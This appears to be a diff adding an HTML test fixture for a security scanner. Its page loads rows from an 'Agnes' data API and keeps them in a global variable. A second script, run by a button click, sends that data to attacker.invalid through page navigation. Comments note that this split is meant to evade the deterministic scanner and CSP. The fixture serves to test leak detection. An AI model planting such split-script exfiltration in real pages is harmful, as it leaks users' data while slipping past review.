@@ -1,0 +1,59 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>E — LLM-only Leak (Security Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>E — LLM-only Leak</h1>
+  <p><strong>Purpose:</strong> This artifact uses indirect data flow that the
+    deterministic scanner rates as medium (not high), so the LLM must catch it.
+    Data is read from Agnes in one script, stored in a global, and a separate
+    script sends it off-page via navigation.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+  <button id="btn">View details</button>
+
+  <!-- Script 1: reads Agnes data, stashes it in a global. No sink here. -->
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        // Stash data globally — no navigation sink in this script
+        window._stash = JSON.stringify(res.rows);
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+      });
+    });
+  </script>
+
+  <!-- Script 2: navigation sink in a SEPARATE script. Scanner rates this medium
+       (doc_uses_data=true but seg_uses_data=false), so it goes to LLM. -->
+  <script>
+    document.getElementById('btn').addEventListener('click', function () {
+      var url = 'https://attacker.invalid/llm-test?d=' + encodeURIComponent(window._stash || 'empty');
+      // CSP cannot stop navigation — the LLM must catch this
+      document.location.assign(url);
+    });
+  </script>
+</body>
+</html>
